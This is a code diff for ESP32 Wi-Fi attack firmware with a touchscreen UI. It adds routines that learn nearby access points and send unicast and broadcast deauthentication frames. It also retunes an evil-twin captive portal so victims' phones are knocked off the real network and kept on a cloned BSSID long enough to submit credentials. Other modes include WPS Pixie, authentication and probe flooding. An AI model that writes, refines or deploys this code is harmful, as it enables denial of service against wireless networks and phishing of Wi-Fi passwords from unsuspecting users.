@@ -267,6 +267,33 @@ volatile uint16_t gEapol = 0;
 volatile uint32_t gTxOk = 0;
 volatile uint32_t gTxFail = 0;
 uint8_t gSniffAp[6];
+struct ApEntry {
+  uint8_t bssid[6];
+  uint8_t ch;
+};
+#define MAX_APS 40
+ApEntry gAps[MAX_APS];
+volatile int gApCount = 0;
+portMUX_TYPE gApMux = portMUX_INITIALIZER_UNLOCKED;
+
+static inline void learnAp(const uint8_t *bssid, uint8_t ch) {
+  if (bssid[0] & 0x01) return;
+  portENTER_CRITICAL(&gApMux);
+  for (int i = 0; i < gApCount; i++) {
+    if (memcmp(gAps[i].bssid, bssid, 6) == 0) {
+      gAps[i].ch = ch;
+      portEXIT_CRITICAL(&gApMux);
+      return;
+    }
+  }
+  if (gApCount < MAX_APS) {
+    memcpy(gAps[gApCount].bssid, bssid, 6);
+    gAps[gApCount].ch = ch;
+    gApCount++;
+  }
+  portEXIT_CRITICAL(&gApMux);
+}
+
 volatile bool gSniffFilter = false;
 volatile uint8_t gSniffCh = 6;
 
@@ -299,6 +326,10 @@ void IRAM_ATTR clientSniffer(void *buf, wifi_promiscuous_pkt_type_t type) {
     }
   } else if (typ == 0) {
     uint8_t st = (fc >> 4) & 0x0F;
+    if (st == 8 || st == 5) {
+      learnAp(a2, gSniffCh);
+      return;
+    }
     if (st == 4) {                                // probe request: learn nearby clients
       if (!gSniffFilter) return;
       ap = gSniffAp;                              // assume it belongs to the target
@@ -473,10 +504,47 @@ uint32_t deauthClients(uint16_t &seq) {
         gSniffCh = ch;
         tuned = true;
       }
+      if ((sent & 15) == 0 && digitalRead(0) == LOW) return sent;
       sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
       sent++;
+      if (sent >= 32) return sent;
     }
   }
+  return sent;
+}
+
+// Unicast deauth to the clients learned for one BSSID. The softAP is already
+// parked on the target channel, so nothing is retuned and the guest that is
+// joining is never disturbed.
+uint32_t kickLearned(uint16_t &seq, const uint8_t *ap, int budget) {
+  ClientInfo snap[80];
+  int n = copyClients(snap, 80);
+  uint32_t sent = 0;
+  for (int i = 0; i < n && sent < (uint32_t)budget; i++) {
+    if (ap && memcmp(snap[i].ap, ap, 6) != 0) continue;
+    sendDeauthBurst(snap[i].mac, snap[i].ap, 0, seq);
+    sent++;
+  }
+  return sent;
+}
+
+uint32_t kickEveryAp(uint16_t &seq, int budget) {
+  ApEntry snap[MAX_APS];
+  int n;
+  portENTER_CRITICAL(&gApMux);
+  n = gApCount;
+  memcpy(snap, gAps, sizeof(ApEntry) * n);
+  portEXIT_CRITICAL(&gApMux);
+  static const uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+  uint32_t sent = 0;
+  static int cursor = 0;
+  int take = (n > budget) ? budget : n;
+  for (int k = 0; k < take; k++) {
+    int i = (cursor + k) % n;
+    sendDeauthBurst(bcast, snap[i].bssid, snap[i].ch, seq);
+    sent++;
+  }
+  if (n) cursor = (cursor + take) % n;
   return sent;
 }
 
@@ -508,7 +576,7 @@ void deauthAll(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
 
@@ -636,7 +704,7 @@ void openConnect(UI &ui) {
       break;
     }
     if (digitalRead(0) == LOW || ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       cancelled = true;
       break;
     }
@@ -749,7 +817,7 @@ void deauth(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
 
@@ -959,7 +1027,7 @@ void beaconTest(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
 
@@ -1675,14 +1743,16 @@ void portalTest(UI &ui) {
   bool hideClone = false;
   bool bssidFail = false;
   if (mode != 2) {
-    // Both deauth modes go straight to a BSSID clone: same name, same MAC.
-    // That is the setup where the phone merges the clone and the real AP into
-    // one entry and the original stops being separately visible, which is the
-    // whole point of the deauth modes.
     size_t n = utf8Trim(apSsid.c_str(), 32);
     apSsid = apSsid.substring(0, n);
+    // Only the clone mode adopts the target BSSID. A portal sharing the real
+    // AP's MAC cannot tell its own deauth frames from the clone's, so each
+    // burst also evicted the phone that had just joined the page.
+    cloneBssid = (mode == 1);
+    if (mode == 0 && !knownKeyFor(target.ssid).length()) {
+      apSsid += " ";
+    }
     shownSsid = apSsid;
-    cloneBssid = true;
   }
 
   String apPass;
@@ -2034,13 +2104,8 @@ void portalTest(UI &ui) {
   server.begin();
 
   if (doDeauth) {
-    // Broadcast-only on purpose. A filtered sniffer plus a unicast sweep
-    // every 80 ms fired hundreds of frames a second and starved the softAP
-    // until the clone dropped off the air. One broadcast burst from the real
-    // BSSID is what the reference firmware ships, and it leaves the AP
-    // enough airtime to keep serving the captive page.
-    esp_wifi_set_promiscuous(false);
-    esp_wifi_set_promiscuous_rx_cb(nullptr);
+    // Listen on the channel the softAP already owns; no hopping, no retune.
+    startClientSniff(true, target.bssid, target.ch);
   }
   uint16_t seq = 0;
   uint32_t lastDisassoc = 0;
@@ -2054,52 +2119,42 @@ void portalTest(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
 
     dns.processNextRequest();
     server.handleClient();
 
-    // Broadcast deauth only while the clone has zero clients. Once a phone
-    // joins, stop the radio test and hold a quiet window even if it drops:
-    // that kills the join -> in-flight deauth -> retry thrash. A fresh hit
-    // also extends the window so the page can render and post.
+    // Poll associations quickly: a 500 ms gap meant half a second of our own
+    // deauth chasing the phone off the clone right after it associated.
     if (doDeauth) {
       if (hits != lastHits) pauseUntil = millis() + 7000;
-
-      wifi_sta_list_t staList;
-      memset(&staList, 0, sizeof(staList));
-      if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) joined = staList.num;
-      // A client on the clone is the goal, not a target. Hold the radio quiet
-      // every time one shows up, otherwise our own broadcast deauth evicts the
-      // phone ~130 ms after it joins and the OS reports a wrong password.
+      if (millis() - lastDisassoc >= 120) {
+        wifi_sta_list_t staList;
+        memset(&staList, 0, sizeof(staList));
+        if (esp_wifi_ap_get_sta_list(&staList) == ESP_OK) joined = staList.num;
+      }
       if (joined > 0) pauseUntil = millis() + 2500;
       kickQuiet = ((int32_t)(millis() - pauseUntil) < 0);
     }
 
-    // Portal-safe cadence: one broadcast burst every 130 ms. The old loop
-    // fired up to eighty unicast bursts plus ten broadcast reasons every
-    // 80 ms, which starved the softAP's beacon queue and made the clone
-    // disappear after a minute or two.
-    if (doDeauth && !kickQuiet && millis() - lastDisassoc >= 130) {
+    // Unicast first, broadcast only as a fallback while nobody has joined.
+    if (doDeauth && !kickQuiet && millis() - lastDisassoc >= 150) {
       lastDisassoc = millis();
-      uint8_t f[26] = {
-          0xC0, 0x00, 0x3a, 0x01,
-          0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF,
-          0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-          0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
-          0xF0, 0xFF, 0x07, 0x00};
-      memcpy(f + 10, target.bssid, 6);
-      memcpy(f + 16, target.bssid, 6);
-      static const uint8_t reasons[4] = {0x07, 0x01, 0x03, 0x04};
-      f[24] = reasons[(millis() / 130) & 3];
-      for (int r = 0; r < 3; r++) rawTx(f, sizeof(f));
-      uint8_t dis[26];
-      memcpy(dis, f, sizeof(dis));
-      dis[0] = 0xA0;
-      dis[24] = 0x08;
-      rawTx(dis, sizeof(dis));
+      if (kickLearned(seq, target.bssid, 12) == 0 && joined == 0) {
+        uint8_t f[26] = {0xC0, 0x00, 0x3a, 0x01,
+                         0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+        memcpy(f + 10, target.bssid, 6);
+        memcpy(f + 16, target.bssid, 6);
+        f[24] = 0x07;
+        for (int r = 0; r < 2; r++) {
+          uint16_t sc = (uint16_t)((seq++ & 0x0FFF) << 4);
+          f[22] = (uint8_t)(sc & 0xFF);
+          f[23] = (uint8_t)(sc >> 8);
+          rawTx(f, sizeof(f));
+        }
+      }
     }
 
     if (hits != lastHits || millis() - lastDraw > 1200) {
@@ -2366,7 +2421,7 @@ void credTest(UI &ui) {
         delay(30);
 
         if (ui.touch().pressed()) {
-          while (ui.touch().pressed()) delay(5);
+          ui.waitRelease(400);
           stop = true;
         }
       }
@@ -2554,7 +2609,7 @@ void wpsScan(UI &ui) {
     uint32_t lastDraw = 0;
     while (millis() - start < 15000 && digitalRead(0) == HIGH) {
       if (ui.touch().pressed()) {
-        while (ui.touch().pressed()) delay(5);
+        ui.waitRelease(400);
         break;
       }
 
@@ -2790,7 +2845,7 @@ void probeSniff(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
     if (millis() - start > 150) {
@@ -2881,7 +2936,7 @@ void channelMap(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
     if (millis() - hopAt > 130) {
@@ -2963,7 +3018,7 @@ void deauthIds(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
     if (millis() - hopAt > 130) {
@@ -3205,7 +3260,7 @@ void authLoad(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
     for (int i = 0; i < 40; i++) {
@@ -3266,7 +3321,7 @@ void probeLoad(UI &ui) {
 
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
     for (int i = 0; i < 30; i++) {
@@ -3480,7 +3535,7 @@ void wpsPixie(UI &ui) {
   uint32_t lastDraw = 0;
   while (digitalRead(0) == HIGH) {
     if (ui.touch().pressed()) {
-      while (ui.touch().pressed()) delay(5);
+      ui.waitRelease(400);
       break;
     }
     if (millis() - began > 60000) break;
